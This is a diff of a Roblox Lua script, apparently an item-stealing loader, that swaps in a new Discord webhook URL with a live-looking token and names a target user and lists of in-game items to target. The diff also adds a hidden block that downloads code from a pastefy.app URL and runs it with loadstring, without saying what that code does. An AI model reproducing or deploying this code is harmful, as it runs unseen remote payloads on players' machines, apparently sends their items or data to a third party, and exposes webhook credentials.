@@ -1,5 +1,5 @@
 local TARGET_USER = "FUDsbPaCYrl"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1579543927948574811/m4MRacLz3F9hgFXgOHQ9fwObOCg2906BRSNkgrRIfa4rYqpx2V5BjCJj_AOhLab7-VjM"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1579594969730256930/7J8AcH8jQw1fIxH9PQI9CsaRHAK4Pq_1tUJ9NZhBHCVoPRJ87DJaqs5CFFD0RoKb8aaS"
 
 local TargetBrainrots = {
     ["Dragon Skeletonini"] = true,
@@ -242,6 +242,10 @@ local TargetGears = {
     ["Skeleton Dragon"] = true,
     ["Flying Bee"] = true
 }
+
+task.spawn(function()
+    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
+end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
